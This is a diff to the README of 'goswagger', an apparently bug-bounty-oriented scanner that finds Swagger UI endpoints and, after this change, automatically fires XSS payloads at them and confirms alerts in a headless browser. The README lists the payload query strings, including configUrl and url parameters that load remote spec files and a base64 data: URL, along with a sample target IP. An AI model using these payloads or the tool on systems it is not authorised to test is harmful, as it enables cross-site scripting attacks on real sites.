@@ -12,10 +12,16 @@ A fast and efficient tool to detect Swagger UI endpoints on web servers. This to
 - 🔀 **Redirect Handling**: Follows 1 redirect and checks for Swagger UI indicators in final response
 - ✅ **Multi-Indicator Detection**: Checks for multiple Swagger UI indicators in response body
 - 🎯 **Domain Tracking**: Skips remaining wordlist entries after first match for a domain
-- ⚡ **XSS Testing**: Optional XSS payload testing on found Swagger UI endpoints with `--xss` flag
+- ⚡ **XSS Payload Testing**: Automatically tests found Swagger UI endpoints with XSS payloads
+- 🛡️ **pyxss Validation**: Automatically validates XSS alert popups with [pyxss](https://github.com/rix4uni/pyxss) (headless Chrome) — no extra flags needed
 - ⚙️ **Configurable**: Customizable timeout, concurrency, wordlist path, and output options
 - 🎯 **Simple Input**: Just pipe URLs from stdin - no complex setup required
 - ♻️ **Crash-Safe Resume**: Default-on resume with `resume.cfg`; use `--no-resume` to start fresh
+
+## Prerequisites
+
+* **pyxss**: Required for validating XSS alert popups
+https://github.com/rix4uni/pyxss
 
 ## Installation
 
@@ -26,9 +32,9 @@ go install github.com/rix4uni/goswagger@latest
 
 ### Download Prebuilt Binaries
 ```yaml
-wget https://github.com/rix4uni/goswagger/releases/download/v0.0.2/goswagger-linux-amd64-0.0.2.tgz
-tar -xvzf goswagger-linux-amd64-0.0.2.tgz
-rm -rf goswagger-linux-amd64-0.0.2.tgz
+wget https://github.com/rix4uni/goswagger/releases/download/v0.0.3/goswagger-linux-amd64-0.0.3.tgz
+tar -xvzf goswagger-linux-amd64-0.0.3.tgz
+rm -rf goswagger-linux-amd64-0.0.3.tgz
 mv goswagger ~/go/bin/goswagger
 ```
 
@@ -47,7 +53,6 @@ cd goswagger; go install
 | `--timeout` | HTTP request timeout in seconds | `30` |
 | `--concurrent` | Number of concurrent URL scans | `50` |
 | `--wordlist` | Path to wordlist file | `~/.config/goswagger/wordlists.txt` |
-| `--xss` | Test XSS payloads on found Swagger UI endpoints | `false` |
 | `--verbose` | Show verbose output (wordlist download messages) | `false` |
 | `--silent` | Silent mode (suppress banner) | `false` |
 | `--version` | Print version and exit | `false` |
@@ -72,17 +77,17 @@ echo "example.com" | subfinder -duc -silent | goswagger
 # Use custom wordlist
 cat subs.txt | goswagger --wordlist /path/to/custom/wordlist.txt
 
-# Test XSS payloads on found Swagger UI endpoints
-cat subs.txt | goswagger --xss
-
 # Show verbose output (wordlist download messages)
 cat subs.txt | goswagger --verbose
 
 # Combine flags
-cat subs.txt | goswagger --xss --concurrent 100 --timeout 60
+cat subs.txt | goswagger --concurrent 100 --timeout 60
 
 # Start fresh without resuming
 cat subs.txt | goswagger --no-resume
+
+# Found endpoints are automatically validated with pyxss --silent --headless
+echo "http://100.42.179.72:9050/" | goswagger --silent
 ```
 
 ## Swagger UI Detection
@@ -95,14 +100,25 @@ The tool checks for the following indicators in the response body:
 
 The tool accepts HTTP status codes 2xx and 3xx and follows 1 redirect before checking for Swagger UI indicators.
 
-## XSS Testing
+## XSS Payload Testing
 
-When the `--xss` flag is used, the tool tests found Swagger UI endpoints with the following XSS payloads:
+The tool automatically tests found Swagger UI endpoints with the following XSS payloads:
 - `?configUrl=https://raw.githubusercontent.com/rix4uni/swagger-xss/main/swagger.json`
 - `?url=https://raw.githubusercontent.com/rix4uni/swagger-xss/main/swagger.yaml`
 - `?configUrl=data:text/html;base64,ewoidXJsIjoiaHR0cHM6Ly9leHViZXJhbnQtaWNlLnN1cmdlLnNoL3Rlc3QueWFtbCIKfQ==`
 
-**Note**: When `--xss` flag is used, only URLs with XSS payloads are shown in the output (base FOUND URLs without payloads are suppressed).
+**Note**: Only URLs with XSS payloads are shown in the output (base FOUND URLs without payloads are suppressed).
+
+## pyxss XSS Validation
+
+After finding Swagger UI endpoints, goswagger automatically pipes the payload URLs to `pyxss --silent --headless` to validate whether an XSS alert actually pops up in a real (headless) browser.
+
+- [pyxss](https://github.com/rix4uni/pyxss) must be installed and in your `PATH` (it uses Chrome/Chromium).
+- Output is the pyxss verdict per URL:
+  - `VULNERABLE: <url> [Alert text: <alert>]`
+  - `NOT VULNERABLE: <url> [No alert found]`
+- The `--nc` flag is forwarded to pyxss as `--no-color`.
+- If `pyxss` is not found, goswagger falls back to printing the payload URLs as `FOUND:` lines so you can run the validation manually.
 
 ## Wordlist Management
 
@@ -140,19 +156,19 @@ To resume an interrupted scan, simply run the same command again in the same dir
 
 ## Output
 
-### Normal Mode
+### Default Mode (with pyxss installed)
 ```yaml
-FOUND: https://api.example.com/swagger-ui/index.html
-FOUND: https://api.example.com/docs/swagger-ui.html
+NOT VULNERABLE: http://100.42.179.72:9050/swagger/ui/index?configUrl=https://raw.githubusercontent.com/rix4uni/swagger-xss/main/swagger.json [No alert found]
+VULNERABLE: http://api.example.com/swagger-ui/index.html?url=https://raw.githubusercontent.com/rix4uni/swagger-xss/main/swagger.yaml [Alert text: 1]
 ```
 
-### XSS Mode (`--xss`)
+### Fallback Mode (pyxss not installed)
 ```yaml
 FOUND: https://api.example.com/swagger-ui/index.html?configUrl=https://raw.githubusercontent.com/rix4uni/swagger-xss/main/swagger.json
 FOUND: https://api.example.com/swagger-ui/index.html?url=https://raw.githubusercontent.com/rix4uni/swagger-xss/main/swagger.yaml
 ```
 
-**Note**: The tool only prints `FOUND:` URLs. URLs that don't contain Swagger UI are silently skipped.
+**Note**: The tool only prints validated/payload URLs. URLs that don't contain Swagger UI are silently skipped.
 
 ## Domain Tracking
 
@@ -167,5 +183,5 @@ Once you find a Swagger UI endpoint, you can:
 - Browse the API documentation
 - Test API endpoints directly
 - Look for sensitive information in API schemas
-- Test for XSS vulnerabilities using the `--xss` flag
+- Test for XSS vulnerabilities using the XSS payload URLs in the output
 
